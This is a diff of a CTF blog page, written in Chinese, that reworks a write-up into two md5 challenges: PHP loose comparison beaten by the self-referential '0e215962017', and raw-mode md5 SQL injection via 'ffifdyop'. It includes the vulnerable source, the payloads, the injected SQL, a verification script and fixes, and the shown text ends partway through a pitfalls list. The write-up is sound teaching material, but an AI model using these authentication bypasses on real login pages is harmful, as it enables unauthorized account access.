@@ -12,10 +12,10 @@
         <meta name="author" content="guang">
       
       
-        <link rel="canonical" href="https://guang12-c.github.io/ctf-notes/blog/php-ffifdyop-md5-login/">
+        <link rel="canonical" href="https://guang12-c.github.io/ctf-notes/blog/php-md5-two-gates/">
       
       
-        <link rel="prev" href="../php-0e-self-reference/">
+        <link rel="prev" href="../myctf-echo-wall/">
       
       
       
@@ -27,7 +27,7 @@
     
     
       
-        <title>登录框写着“md5 加密很安全”——用 ffifdyop 拆掉它 - guang's CTF Notes</title>
+        <title>两道 md5 关卡：先过 0e 自指，再过 ffifdyop - guang's CTF Notes</title>
       
     
     
@@ -65,7 +65,7 @@
 
   <meta property="og:type" content="website">
   <meta property="og:site_name" content="guang's CTF Notes">
-  <meta property="og:title" content="登录框写着“md5 加密很安全”——用 ffifdyop 拆掉它">
+  <meta property="og:title" content="两道 md5 关卡：先过 0e 自指，再过 ffifdyop">
   <meta property="og:description" content="Web 安全知识点整理 + 靶场 Writeup">
   <meta property="og:image" content="https://guang12-c.github.io/ctf-notes/assets/og.png">
   <meta name="twitter:card" content="summary_large_image">
@@ -90,7 +90,7 @@
     <div data-md-component="skip">
       
         
-        <a href="#md5-ffifdyop" class="md-skip">
+        <a href="#md5-0e-ffifdyop" class="md-skip">
           跳转至
         </a>
       
@@ -124,7 +124,7 @@
         <div class="md-header__topic" data-md-component="header-topic">
           <span class="md-ellipsis">
             
-              登录框写着“md5 加密很安全”——用 ffifdyop 拆掉它
+              两道 md5 关卡：先过 0e 自指，再过 ffifdyop
             
           </span>
         </div>
@@ -3749,7 +3749,7 @@
   <a href="#_1" class="md-nav__link">
     <span class="md-ellipsis">
       
-        题目现象
+        题目概述
       
     </span>
   </a>
@@ -3757,6 +3757,29 @@
 </li>
       
         <li class="md-nav__item">
+  <a href="#0e215962017" class="md-nav__link">
+    <span class="md-ellipsis">
+      
+        第一关：0e215962017
+      
+    </span>
+  </a>
+  
+    <nav class="md-nav" aria-label="第一关：0e215962017">
+      <ul class="md-nav__list">
+        
+          <li class="md-nav__item">
+  <a href="#_2" class="md-nav__link">
+    <span class="md-ellipsis">
+      
+        源码
+      
+    </span>
+  </a>
+  
+</li>
+        
+          <li class="md-nav__item">
   <a href="#payload" class="md-nav__link">
     <span class="md-ellipsis">
       
@@ -3766,46 +3789,12 @@
   </a>
   
 </li>
-      
-        <li class="md-nav__item">
-  <a href="#_2" class="md-nav__link">
+        
+          <li class="md-nav__item">
+  <a href="#_3" class="md-nav__link">
     <span class="md-ellipsis">
       
         原理
-      
-    </span>
-  </a>
-  
-    <nav class="md-nav" aria-label="原理">
-      <ul class="md-nav__list">
-        
-          <li class="md-nav__item">
-  <a href="#php-md5" class="md-nav__link">
-    <span class="md-ellipsis">
-      
-        第一步：php 的 md5 有两个模式
-      
-    </span>
-  </a>
-  
-</li>
-        
-          <li class="md-nav__item">
-  <a href="#16-or6" class="md-nav__link">
-    <span class="md-ellipsis">
-      
-        第二步：这 16 字节里有 'or'6
-      
-    </span>
-  </a>
-  
-</li>
-        
-          <li class="md-nav__item">
-  <a href="#sql" class="md-nav__link">
-    <span class="md-ellipsis">
-      
-        第三步：拼进 SQL 长这样
       
     </span>
   </a>
@@ -3821,18 +3810,57 @@
   <a href="#ffifdyop" class="md-nav__link">
     <span class="md-ellipsis">
       
-        为什么偏偏是 ffifdyop
+        第二关：ffifdyop
+      
+    </span>
+  </a>
+  
+    <nav class="md-nav" aria-label="第二关：ffifdyop">
+      <ul class="md-nav__list">
+        
+          <li class="md-nav__item">
+  <a href="#_4" class="md-nav__link">
+    <span class="md-ellipsis">
+      
+        现象
       
     </span>
   </a>
   
 </li>
-      
-        <li class="md-nav__item">
-  <a href="#_3" class="md-nav__link">
+        
+          <li class="md-nav__item">
+  <a href="#payload_1" class="md-nav__link">
     <span class="md-ellipsis">
       
-        修复方式
+        Payload
+      
+    </span>
+  </a>
+  
+</li>
+        
+          <li class="md-nav__item">
+  <a href="#_5" class="md-nav__link">
+    <span class="md-ellipsis">
+      
+        原理
+      
+    </span>
+  </a>
+  
+</li>
+        
+      </ul>
+    </nav>
+  
+</li>
+      
+        <li class="md-nav__item">
+  <a href="#_6" class="md-nav__link">
+    <span class="md-ellipsis">
+      
+        两关对比
       
     </span>
   </a>
@@ -3876,7 +3904,7 @@
                     <li class="md-nav__item">
                       <div class="md-nav__link">
                         <svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 24 24"><path d="M19 19H5V8h14m-3-7v2H8V1H6v2H5c-1.11 0-2 .89-2 2v14a2 2 0 0 0 2 2h14a2 2 0 0 0 2-2V5a2 2 0 0 0-2-2h-1V1m-1 11h-5v5h5z"/></svg>
-                        <time datetime="2026-12-02 21:00:00+00:00" class="md-ellipsis">2026-12-02</time>
+                        <time datetime="2026-12-02 21:20:00+00:00" class="md-ellipsis">2026-12-02</time>
                       </div>
                     </li>
                     
@@ -3889,7 +3917,8 @@
                             
                               <a href="../category/php/">PHP</a>, 
                               <a href="../category/web/">Web</a>, 
-                              <a href="../category/sql%E6%B3%A8%E5%85%A5/">SQL注入</a></span>
+                              <a href="../category/sql%E6%B3%A8%E5%85%A5/">SQL注入</a>, 
+                              <a href="../category/%E5%BC%B1%E7%B1%BB%E5%9E%8B/">弱类型</a></span>
                         </div>
                       </li>
                     
@@ -3927,121 +3956,167 @@
   
 
 
-<h1 id="md5-ffifdyop">登录框写着“md5 加密很安全”——用 <code>ffifdyop</code> 拆掉它<a class="headerlink" href="#md5-ffifdyop" title="Permanent link">&para;</a></h1>
+<h1 id="md5-0e-ffifdyop">两道 md5 关卡：先过 <code>0e</code> 自指，再过 <code>ffifdyop</code><a class="headerlink" href="#md5-0e-ffifdyop" title="Permanent link">&para;</a></h1>
 <blockquote>
-<p><strong>题目类型</strong>：<code>md5($pass, true)</code> 二进制输出导致的 SQL 注入</p>
+<p><strong>题目类型</strong>：PHP 弱类型比较 + <code>md5($pass, true)</code> 二进制注入</p>
 <p><strong>Flag</strong>：<code>CTF2{49ab32f0-d1d7-41e5-9640-7a31c83274db}</code></p>
 </blockquote>
 <hr />
-<h2 id="_1">题目现象<a class="headerlink" href="#_1" title="Permanent link">&para;</a></h2>
-<p><strong>一个登录页面，只要 <code>password</code> 一个参数。源码里只有一句提示：</strong></p>
-<div class="language-html highlight"><pre><span></span><code><span id="__span-0-1"><a id="__codelineno-0-1" name="__codelineno-0-1" href="#__codelineno-0-1"></a><span class="cm">&lt;!--        md5加密，很安全！--&gt;</span>
+<h2 id="_1">题目概述<a class="headerlink" href="#_1" title="Permanent link">&para;</a></h2>
+<p><strong>同一道题分两关：</strong></p>
+<div class="language-text highlight"><pre><span></span><code><span id="__span-0-1"><a id="__codelineno-0-1" name="__codelineno-0-1" href="#__codelineno-0-1"></a>第一关  index.php            $fir == md5($fir)          → 0e 自指
+</span><span id="__span-0-2"><a id="__codelineno-0-2" name="__codelineno-0-2" href="#__codelineno-0-2"></a>第二关  TheFlagFi1e.php      登录框，注释“md5加密，很安全！” → ffifdyop
 </span></code></pre></div>
-<p><strong>这句话本身就是出题人的嘲讽。</strong>md5 “安全”的前提是它只用来存哈希，<strong>但如果这个哈希被直接拼进 SQL，就不安全了。</strong></p>
+<p><strong>两关都在讲“md5 不可靠”，但机理完全不同。</strong>这篇把两关放在一起，正好对比。</p>
 <hr />
-<h2 id="payload">Payload<a class="headerlink" href="#payload" title="Permanent link">&para;</a></h2>
-<div class="language-text highlight"><pre><span></span><code><span id="__span-1-1"><a id="__codelineno-1-1" name="__codelineno-1-1" href="#__codelineno-1-1"></a>password=ffifdyop
+<h2 id="0e215962017">第一关：<code>0e215962017</code><a class="headerlink" href="#0e215962017" title="Permanent link">&para;</a></h2>
+<h3 id="_2">源码<a class="headerlink" href="#_2" title="Permanent link">&para;</a></h3>
+<div class="language-php highlight"><pre><span></span><code><span id="__span-1-1"><a id="__codelineno-1-1" name="__codelineno-1-1" href="#__codelineno-1-1"></a><span class="cp">&lt;?php</span>
+</span><span id="__span-1-2"><a id="__codelineno-1-2" name="__codelineno-1-2" href="#__codelineno-1-2"></a>    <span class="nb">error_reporting</span><span class="p">(</span><span class="mi">0</span><span class="p">);</span>
+</span><span id="__span-1-3"><a id="__codelineno-1-3" name="__codelineno-1-3" href="#__codelineno-1-3"></a>    <span class="nb">highlight_file</span><span class="p">(</span><span class="no">__FILE__</span><span class="p">);</span>
+</span><span id="__span-1-4"><a id="__codelineno-1-4" name="__codelineno-1-4" href="#__codelineno-1-4"></a>    <span class="k">include_once</span> <span class="s1">'flag.php'</span><span class="p">;</span>
+</span><span id="__span-1-5"><a id="__codelineno-1-5" name="__codelineno-1-5" href="#__codelineno-1-5"></a>    <span class="nv">$fir</span> <span class="o">=</span> <span class="nv">$_GET</span><span class="p">[</span><span class="s1">'fir'</span><span class="p">];</span>
+</span><span id="__span-1-6"><a id="__codelineno-1-6" name="__codelineno-1-6" href="#__codelineno-1-6"></a>    <span class="k">if</span> <span class="p">(</span><span class="nb">isset</span><span class="p">(</span><span class="nv">$_GET</span><span class="p">[</span><span class="s1">'fir'</span><span class="p">])){</span>
+</span><span id="__span-1-7"><a id="__codelineno-1-7" name="__codelineno-1-7" href="#__codelineno-1-7"></a>        <span class="k">if</span> <span class="p">(</span><span class="nv">$fir</span> <span class="o">==</span> <span class="nb">md5</span><span class="p">(</span><span class="nv">$fir</span><span class="p">)){</span>
+</span><span id="__span-1-8"><a id="__codelineno-1-8" name="__codelineno-1-8" href="#__codelineno-1-8"></a>            <span class="k">echo</span> <span class="nv">$flag1</span><span class="p">;</span>
+</span><span id="__span-1-9"><a id="__codelineno-1-9" name="__codelineno-1-9" href="#__codelineno-1-9"></a>        <span class="p">}</span>
+</span><span id="__span-1-10"><a id="__codelineno-1-10" name="__codelineno-1-10" href="#__codelineno-1-10"></a>    <span class="p">}</span>
 </span></code></pre></div>
-<p><strong>直接登录成功，拿到 flag。</strong></p>
+<h3 id="payload">Payload<a class="headerlink" href="#payload" title="Permanent link">&para;</a></h3>
+<div class="language-text highlight"><pre><span></span><code><span id="__span-2-1"><a id="__codelineno-2-1" name="__codelineno-2-1" href="#__codelineno-2-1"></a>/?fir=0e215962017
+</span></code></pre></div>
+<h3 id="_3">原理<a class="headerlink" href="#_3" title="Permanent link">&para;</a></h3>
+<p><strong><code>0e</code> 后面跟一串数字，是科学计数法：任何这样的字符串，数值上都是 0。</strong></p>
+<div class="language-text highlight"><pre><span></span><code><span id="__span-3-1"><a id="__codelineno-3-1" name="__codelineno-3-1" href="#__codelineno-3-1"></a>fir       = 0e215962017
+</span><span id="__span-3-2"><a id="__codelineno-3-2" name="__codelineno-3-2" href="#__codelineno-3-2"></a>md5(fir)  = 0e291242476940776845150308577824
+</span></code></pre></div>
+<p><strong>两边都是“0 × 10ⁿ”，转成数字后都是 0，<code>0 == 0</code> 成立。</strong></p>
+<p><strong>这题的特点在于“自指”：不只 md5 结果是 <code>0e</code> 形式，原文自己也得是。</strong>能凑出来的极少，<code>0e215962017</code> 是最常用的一个。</p>
 <hr />
-<h2 id="_2">原理<a class="headerlink" href="#_2" title="Permanent link">&para;</a></h2>
-<h3 id="php-md5">第一步：php 的 md5 有两个模式<a class="headerlink" href="#php-md5" title="Permanent link">&para;</a></h3>
-<div class="language-php highlight"><pre><span></span><code><span id="__span-2-1"><a id="__codelineno-2-1" name="__codelineno-2-1" href="#__codelineno-2-1"></a><span class="x">md5("ffifdyop")        // 276f722736c95d99e921722cf9ed621c   （十六进制字符串）</span>
-</span><span id="__span-2-2"><a id="__codelineno-2-2" name="__codelineno-2-2" href="#__codelineno-2-2"></a><span class="x">md5("ffifdyop", true)  // "'or'6\xc9]\x99\xe9!r,\xf9\xedb\x1c" （原始二进制）</span>
+<h2 id="ffifdyop">第二关：<code>ffifdyop</code><a class="headerlink" href="#ffifdyop" title="Permanent link">&para;</a></h2>
+<h3 id="_4">现象<a class="headerlink" href="#_4" title="Permanent link">&para;</a></h3>
+<p><strong>一个只有 <code>password</code> 一个参数的登录框，源码里藏着一句嘲讽：</strong></p>
+<div class="language-html highlight"><pre><span></span><code><span id="__span-4-1"><a id="__codelineno-4-1" name="__codelineno-4-1" href="#__codelineno-4-1"></a><span class="cm">&lt;!--        md5加密，很安全！--&gt;</span>
 </span></code></pre></div>
-<p><strong>第二个参数 <code>true</code> 时，返回的是 16 字节的</strong>原始二进制<strong>，不是 32 位十六进制。</strong></p>
-<h3 id="16-or6">第二步：这 16 字节里有 <code>'or'6</code><a class="headerlink" href="#16-or6" title="Permanent link">&para;</a></h3>
-<div class="language-text highlight"><pre><span></span><code><span id="__span-3-1"><a id="__codelineno-3-1" name="__codelineno-3-1" href="#__codelineno-3-1"></a>' o r ' 6 \xc9 ] \x99 ...
+<h3 id="payload_1">Payload<a class="headerlink" href="#payload_1" title="Permanent link">&para;</a></h3>
+<div class="language-text highlight"><pre><span></span><code><span id="__span-5-1"><a id="__codelineno-5-1" name="__codelineno-5-1" href="#__codelineno-5-1"></a>password=ffifdyop
 </span></code></pre></div>
-<p><strong>前六个字节是 <code>'or'6</code>——刚好是一个能闭合引号的注入片段。</strong></p>
-<h3 id="sql">第三步：拼进 SQL 长这样<a class="headerlink" href="#sql" title="Permanent link">&para;</a></h3>
-<p><strong>假设后端代码是：</strong></p>
-<div class="language-php highlight"><pre><span></span><code><span id="__span-4-1"><a id="__codelineno-4-1" name="__codelineno-4-1" href="#__codelineno-4-1"></a><span class="x">$pass = md5($_POST['password'], true);</span>
-</span><span id="__span-4-2"><a id="__codelineno-4-2" name="__codelineno-4-2" href="#__codelineno-4-2"></a><span class="x">$sql  = "SELECT * FROM users WHERE password = '$pass'";</span>
+<h3 id="_5">原理<a class="headerlink" href="#_5" title="Permanent link">&para;</a></h3>
+<p><strong>PHP 的 <code>md5()</code> 有两个模式：</strong></p>
+<div class="language-php highlight"><pre><span></span><code><span id="__span-6-1"><a id="__codelineno-6-1" name="__codelineno-6-1" href="#__codelineno-6-1"></a><span class="x">md5("ffifdyop")        // 276f722736c95d99e921722cf9ed621c  （32 位十六进制）</span>
+</span><span id="__span-6-2"><a id="__codelineno-6-2" name="__codelineno-6-2" href="#__codelineno-6-2"></a><span class="x">md5("ffifdyop", true)  // "'or'6\xc9]\x99\xe9!r,\xf9\xedb\x1c" （16 字节原始二进制）</span>
 </span></code></pre></div>
-<p><strong>代入 <code>ffifdyop</code> 后：</strong></p>
-<div class="language-sql highlight"><pre><span></span><code><span id="__span-5-1"><a id="__codelineno-5-1" name="__codelineno-5-1" href="#__codelineno-5-1"></a><span class="k">SELECT</span><span class="w"> </span><span class="o">*</span><span class="w"> </span><span class="k">FROM</span><span class="w"> </span><span class="n">users</span><span class="w"> </span><span class="k">WHERE</span><span class="w"> </span><span class="n">password</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="s1">''</span><span class="k">or</span><span class="s1">'6\xc9]\x99...'</span>
+<p><strong>第二个参数为 <code>true</code> 时，返回原始字节——里面就可能有引号。</strong></p>
+<p><strong>前六个字节正好是 <code>'or'6</code>：</strong></p>
+<div class="language-text highlight"><pre><span></span><code><span id="__span-7-1"><a id="__codelineno-7-1" name="__codelineno-7-1" href="#__codelineno-7-1"></a>27 6f 72 27 36 ...
+</span><span id="__span-7-2"><a id="__codelineno-7-2" name="__codelineno-7-2" href="#__codelineno-7-2"></a>'  o  r  '  6
 </span></code></pre></div>
-<p><strong>拆开看：</strong></p>
-<div class="language-sql highlight"><pre><span></span><code><span id="__span-6-1"><a id="__codelineno-6-1" name="__codelineno-6-1" href="#__codelineno-6-1"></a><span class="n">password</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="s1">''</span><span class="w">        </span><span class="err">←</span><span class="w"> </span><span class="err">空字符串</span>
-</span><span id="__span-6-2"><a id="__codelineno-6-2" name="__codelineno-6-2" href="#__codelineno-6-2"></a><span class="k">or</span><span class="w"> </span><span class="s1">'6\xc9...'</span><span class="w">        </span><span class="err">←</span><span class="w"> </span><span class="err">非零字符串，布尔为真</span>
+<p><strong>拼进 SQL 后：</strong></p>
+<div class="language-sql highlight"><pre><span></span><code><span id="__span-8-1"><a id="__codelineno-8-1" name="__codelineno-8-1" href="#__codelineno-8-1"></a><span class="k">SELECT</span><span class="w"> </span><span class="o">*</span><span class="w"> </span><span class="k">FROM</span><span class="w"> </span><span class="n">users</span><span class="w"> </span><span class="k">WHERE</span><span class="w"> </span><span class="n">password</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="s1">''</span><span class="k">or</span><span class="s1">'6\xc9...'</span>
 </span></code></pre></div>
-<p><strong><code>'' or 非零字符串</code> → 永真 → 查出第一条用户 → 登录成功。</strong></p>
+<div class="language-sql highlight"><pre><span></span><code><span id="__span-9-1"><a id="__codelineno-9-1" name="__codelineno-9-1" href="#__codelineno-9-1"></a><span class="n">password</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="s1">''</span><span class="w">        </span><span class="err">←</span><span class="w"> </span><span class="err">空</span>
+</span><span id="__span-9-2"><a id="__codelineno-9-2" name="__codelineno-9-2" href="#__codelineno-9-2"></a><span class="k">or</span><span class="w"> </span><span class="s1">'6\xc9...'</span><span class="w">        </span><span class="err">←</span><span class="w"> </span><span class="err">非零字符串，布尔为真</span>
+</span></code></pre></div>
+<p><strong><code>'' or 非零字符串</code> 恒真 → 查出第一条用户 → 登录成功 → 拿到 flag。</strong></p>
 <hr />
-<h2 id="ffifdyop">为什么偏偏是 ffifdyop<a class="headerlink" href="#ffifdyop" title="Permanent link">&para;</a></h2>
-<p><strong>不是随便一个字符串都行。</strong>要同时满足：</p>
-<div class="language-text highlight"><pre><span></span><code><span id="__span-7-1"><a id="__codelineno-7-1" name="__codelineno-7-1" href="#__codelineno-7-1"></a>① 它的 md5 原始二进制里，要出现 ' 或 " 来闭合引号
-</span><span id="__span-7-2"><a id="__codelineno-7-2" name="__codelineno-7-2" href="#__codelineno-7-2"></a>② 闭合之后还要凑出 or 和一个恒真表达式
-</span></code></pre></div>
-<p><strong><code>ffifdyop</code> 是经过筛选出来的一个特例，</strong>它的 md5 原始字节：</p>
-<div class="language-text highlight"><pre><span></span><code><span id="__span-8-1"><a id="__codelineno-8-1" name="__codelineno-8-1" href="#__codelineno-8-1"></a>27 6f 72 27 36 c9 5d 99 e9 21 72 2c f9 ed 62 1c
-</span><span id="__span-8-2"><a id="__codelineno-8-2" name="__codelineno-8-2" href="#__codelineno-8-2"></a>'  o  r  '  6  ...
-</span></code></pre></div>
-<p><strong>这是公开的、被反复使用的经典值，记住它就行。</strong></p>
+<h2 id="_6">两关对比<a class="headerlink" href="#_6" title="Permanent link">&para;</a></h2>
+<table>
+<thead>
+<tr>
+<th></th>
+<th>第一关</th>
+<th>第二关</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>漏洞位置</td>
+<td><code>==</code> 弱类型比较</td>
+<td>SQL 字符串拼接</td>
+</tr>
+<tr>
+<td>利用的 md5 特性</td>
+<td>返回值是数字字符串</td>
+<td><code>raw</code> 模式返回任意字节</td>
+</tr>
+<tr>
+<td>Payload</td>
+<td><code>0e215962017</code></td>
+<td><code>ffifdyop</code></td>
+</tr>
+<tr>
+<td>为什么生效</td>
+<td><code>"0e..."</code> 被当成数字 0</td>
+<td><code>'or'6</code> 闭合引号并恒真</td>
+</tr>
+<tr>
+<td>修复</td>
+<td>改成 <code>===</code></td>
+<td>参数化查询 + 不用 raw 模式</td>
+</tr>
+</tbody>
+</table>
+<p><strong>同一个 <code>md5</code> 函数，两种“不可靠”：一种是返回值的</strong>类型<strong>，一种是返回值的</strong>字节内容<strong>。</strong></p>
 <hr />
 <table>
 <thead>
 <tr>
 <th>写法</th>
 <th>返回值</th>
-<th>能否注入</th>
+<th>能不能利用</th>
 </tr>
 </thead>
 <tbody>
 <tr>
 <td><code>md5($p)</code></td>
-<td>32 位十六进制，只有 <code>0-9a-f</code></td>
-<td>不含引号，<strong>不能</strong></td>
+<td>32 位十六进制，只含 <code>0-9a-f</code></td>
+<td>不能注 SQL，但可能被 <code>0e</code> 骗</td>
 </tr>
 <tr>
 <td><code>md5($p, true)</code></td>
-<td>16 字节原始二进制，可能含 <code>'</code>、<code>"</code></td>
-<td><strong>可能</strong></td>
+<td>16 字节原始二进制</td>
+<td>可能含 <code>'</code>，可注 SQL</td>
 </tr>
 <tr>
-<td><code>password_hash()</code></td>
-<td><code>$2y$10$...</code>，含 <code>$</code> <code>.</code> <code>/</code></td>
-<td>需另找绕过</td>
+<td><code>$a == md5($a)</code></td>
+<td>—</td>
+<td>找一个自指 <code>0e</code> 值即可</td>
+</tr>
+<tr>
+<td><code>$a === md5($a)</code></td>
+<td>—</td>
+<td>过不了</td>
 </tr>
 </tbody>
 </table>
 <hr />
-<h2 id="_3">修复方式<a class="headerlink" href="#_3" title="Permanent link">&para;</a></h2>
-<p><strong>三层，任何一层做对都能挡住：</strong></p>
-<div class="language-php highlight"><pre><span></span><code><span id="__span-9-1"><a id="__codelineno-9-1" name="__codelineno-9-1" href="#__codelineno-9-1"></a><span class="x">// ① 不要用 md5 存密码</span>
-</span><span id="__span-9-2"><a id="__codelineno-9-2" name="__codelineno-9-2" href="#__codelineno-9-2"></a><span class="x">$hash = password_hash($password, PASSWORD_DEFAULT);</span>
-</span><span id="__span-9-3"><a id="__codelineno-9-3" name="__codelineno-9-3" href="#__codelineno-9-3"></a><span class="x">password_verify($password, $hash);</span>
-</span><span id="__span-9-4"><a id="__codelineno-9-4" name="__codelineno-9-4" href="#__codelineno-9-4"></a>
-</span><span id="__span-9-5"><a id="__codelineno-9-5" name="__codelineno-9-5" href="#__codelineno-9-5"></a><span class="x">// ② 必须用参数化查询，绝不拼字符串</span>
-</span><span id="__span-9-6"><a id="__codelineno-9-6" name="__codelineno-9-6" href="#__codelineno-9-6"></a><span class="x">$stmt = $pdo-&gt;prepare("SELECT * FROM users WHERE username = ?");</span>
-</span><span id="__span-9-7"><a id="__codelineno-9-7" name="__codelineno-9-7" href="#__codelineno-9-7"></a><span class="x">$stmt-&gt;execute([$username]);</span>
-</span><span id="__span-9-8"><a id="__codelineno-9-8" name="__codelineno-9-8" href="#__codelineno-9-8"></a>
-</span><span id="__span-9-9"><a id="__codelineno-9-9" name="__codelineno-9-9" href="#__codelineno-9-9"></a><span class="x">// ③ 就算非用 md5，也别用 raw 模式</span>
-</span><span id="__span-9-10"><a id="__codelineno-9-10" name="__codelineno-9-10" href="#__codelineno-9-10"></a><span class="x">md5($password)   // false 或不传第二个参数，返回值只含十六进制字符</span>
-</span></code></pre></div>
-<p><strong>根因不是 md5 弱，是“把哈希当可信数据拼进 SQL”。</strong>参数化查询能挡住所有注入，<strong>不管哈希长什么样。</strong></p>
-<hr />
 <details class="note">
-<summary>验证脚本</summary>
+<summary>两个 payload 的原理验证</summary>
 <div class="language-python highlight"><pre><span></span><code><span id="__span-10-1"><a id="__codelineno-10-1" name="__codelineno-10-1" href="#__codelineno-10-1"></a><span class="kn">import</span><span class="w"> </span><span class="nn">hashlib</span>
 </span><span id="__span-10-2"><a id="__codelineno-10-2" name="__codelineno-10-2" href="#__codelineno-10-2"></a>
-</span><span id="__span-10-3"><a id="__codelineno-10-3" name="__codelineno-10-3" href="#__codelineno-10-3"></a><span class="n">s</span> <span class="o">=</span> <span class="s2">"ffifdyop"</span>
-</span><span id="__span-10-4"><a id="__codelineno-10-4" name="__codelineno-10-4" href="#__codelineno-10-4"></a><span class="nb">print</span><span class="p">(</span><span class="s2">"hex :"</span><span class="p">,</span> <span class="n">hashlib</span><span class="o">.</span><span class="n">md5</span><span class="p">(</span><span class="n">s</span><span class="o">.</span><span class="n">encode</span><span class="p">())</span><span class="o">.</span><span class="n">hexdigest</span><span class="p">())</span>
-</span><span id="__span-10-5"><a id="__codelineno-10-5" name="__codelineno-10-5" href="#__codelineno-10-5"></a><span class="nb">print</span><span class="p">(</span><span class="s2">"raw :"</span><span class="p">,</span> <span class="nb">bytes</span><span class="o">.</span><span class="n">fromhex</span><span class="p">(</span><span class="n">hashlib</span><span class="o">.</span><span class="n">md5</span><span class="p">(</span><span class="n">s</span><span class="o">.</span><span class="n">encode</span><span class="p">())</span><span class="o">.</span><span class="n">hexdigest</span><span class="p">()))</span>
-</span></code></pre></div>
-<p>输出：</p>
-<div class="language-text highlight"><pre><span></span><code><span id="__span-11-1"><a id="__codelineno-11-1" name="__codelineno-11-1" href="#__codelineno-11-1"></a>hex : 276f722736c95d99e921722cf9ed621c
-</span><span id="__span-11-2"><a id="__codelineno-11-2" name="__codelineno-11-2" href="#__codelineno-11-2"></a>raw : b"'or'6\xc9]\x99\xe9!r,\xf9\xedb\x1c"
+</span><span id="__span-10-3"><a id="__codelineno-10-3" name="__codelineno-10-3" href="#__codelineno-10-3"></a><span class="c1"># 第一关：自指 0e</span>
+</span><span id="__span-10-4"><a id="__codelineno-10-4" name="__codelineno-10-4" href="#__codelineno-10-4"></a><span class="n">s</span> <span class="o">=</span> <span class="s2">"0e215962017"</span>
+</span><span id="__span-10-5"><a id="__codelineno-10-5" name="__codelineno-10-5" href="#__codelineno-10-5"></a><span class="n">h</span> <span class="o">=</span> <span class="n">hashlib</span><span class="o">.</span><span class="n">md5</span><span class="p">(</span><span class="n">s</span><span class="o">.</span><span class="n">encode</span><span class="p">())</span><span class="o">.</span><span class="n">hexdigest</span><span class="p">()</span>
+</span><span id="__span-10-6"><a id="__codelineno-10-6" name="__codelineno-10-6" href="#__codelineno-10-6"></a><span class="nb">print</span><span class="p">(</span><span class="s2">"原文      :"</span><span class="p">,</span> <span class="n">s</span><span class="p">,</span> <span class="s2">"| 是 0e 形式:"</span><span class="p">,</span> <span class="n">s</span><span class="o">.</span><span class="n">startswith</span><span class="p">(</span><span class="s2">"0e"</span><span class="p">)</span> <span class="ow">and</span> <span class="n">s</span><span class="p">[</span><span class="mi">2</span><span class="p">:]</span><span class="o">.</span><span class="n">isdigit</span><span class="p">())</span>
+</span><span id="__span-10-7"><a id="__codelineno-10-7" name="__codelineno-10-7" href="#__codelineno-10-7"></a><span class="nb">print</span><span class="p">(</span><span class="s2">"md5(原文) :"</span><span class="p">,</span> <span class="n">h</span><span class="p">,</span> <span class="s2">"| 是 0e 形式:"</span><span class="p">,</span> <span class="n">h</span><span class="o">.</span><span class="n">startswith</span><span class="p">(</span><span class="s2">"0e"</span><span class="p">)</span> <span class="ow">and</span> <span class="n">h</span><span class="p">[</span><span class="mi">2</span><span class="p">:]</span><span class="o">.</span><span class="n">isdigit</span><span class="p">())</span>
+</span><span id="__span-10-8"><a id="__codelineno-10-8" name="__codelineno-10-8" href="#__codelineno-10-8"></a><span class="nb">print</span><span class="p">(</span><span class="s2">"数值比较   :"</span><span class="p">,</span> <span class="nb">float</span><span class="p">(</span><span class="n">s</span><span class="p">)</span> <span class="o">==</span> <span class="nb">float</span><span class="p">(</span><span class="n">h</span><span class="p">))</span>
+</span><span id="__span-10-9"><a id="__codelineno-10-9" name="__codelineno-10-9" href="#__codelineno-10-9"></a>
+</span><span id="__span-10-10"><a id="__codelineno-10-10" name="__codelineno-10-10" href="#__codelineno-10-10"></a><span class="c1"># 第二关：raw 模式</span>
+</span><span id="__span-10-11"><a id="__codelineno-10-11" name="__codelineno-10-11" href="#__codelineno-10-11"></a><span class="n">raw</span> <span class="o">=</span> <span class="nb">bytes</span><span class="o">.</span><span class="n">fromhex</span><span class="p">(</span><span class="n">hashlib</span><span class="o">.</span><span class="n">md5</span><span class="p">(</span><span class="sa">b</span><span class="s2">"ffifdyop"</span><span class="p">)</span><span class="o">.</span><span class="n">hexdigest</span><span class="p">())</span>
+</span><span id="__span-10-12"><a id="__codelineno-10-12" name="__codelineno-10-12" href="#__codelineno-10-12"></a><span class="nb">print</span><span class="p">(</span><span class="s2">"ffifdyop 的 md5 原始字节:"</span><span class="p">,</span> <span class="n">raw</span><span class="p">)</span>
+</span><span id="__span-10-13"><a id="__codelineno-10-13" name="__codelineno-10-13" href="#__codelineno-10-13"></a><span class="nb">print</span><span class="p">(</span><span class="s2">"前六字节:"</span><span class="p">,</span> <span class="n">raw</span><span class="p">[:</span><span class="mi">6</span><span class="p">])</span>
 </span></code></pre></div>
 </details>
 <details class="note">
-<summary>判断这类题的顺序</summary>
-<div class="language-text highlight"><pre><span></span><code><span id="__span-12-1"><a id="__codelineno-12-1" name="__codelineno-12-1" href="#__codelineno-12-1"></a>① 看到 md5 + 登录框 + SQL     → 想 ffifdyop
-</span><span id="__span-12-2"><a id="__codelineno-12-2" name="__codelineno-12-2" href="#__codelineno-12-2"></a>② 看到 md5(..., true) 或在源码里看到第三个参数 → 基本确定
-</span><span id="__span-12-3"><a id="__codelineno-12-3" name="__codelineno-12-3" href="#__codelineno-12-3"></a>③ 不确定时直接试 password=ffifdyop，成本一条请求
-</span><span id="__span-12-4"><a id="__codelineno-12-4" name="__codelineno-12-4" href="#__codelineno-12-4"></a>④ 试了不对，再回头看是不是 0e 弱类型
-</span></code></pre></div>
-<p><strong>一句总结：<code>md5()</code> 默认是安全的十六进制，<code>md5(..., true)</code> 给的是</strong>任意字节<strong>——任意字节能干的事，就包括 SQL 注入。</strong></p>
+<summary>这题踩的坑</summary>
+<p><strong>① 卡在第一关，用常见 0e 碰撞值</strong></p>
+<p><strong><code>240610708</code>、<code>QNKCDZO</code> 那些是“两个不同原文的 md5 碰撞”用的。</strong>这题比的是“原文 vs 自己的 md5”，<strong>必须用自指值。</strong></p>
+<p><strong>② 第二关当成弱口令爆破</strong></p>
+<p><strong>登录框 + md5，很容易往爆破方向想。</strong>但提示“md5加密”已经点明了：<strong>问题出在 md5 的用法，不是密码强度。</strong></p>
+<p><strong>③ 试 <code>admin</code> / <code>password</code> 之类</strong></p>
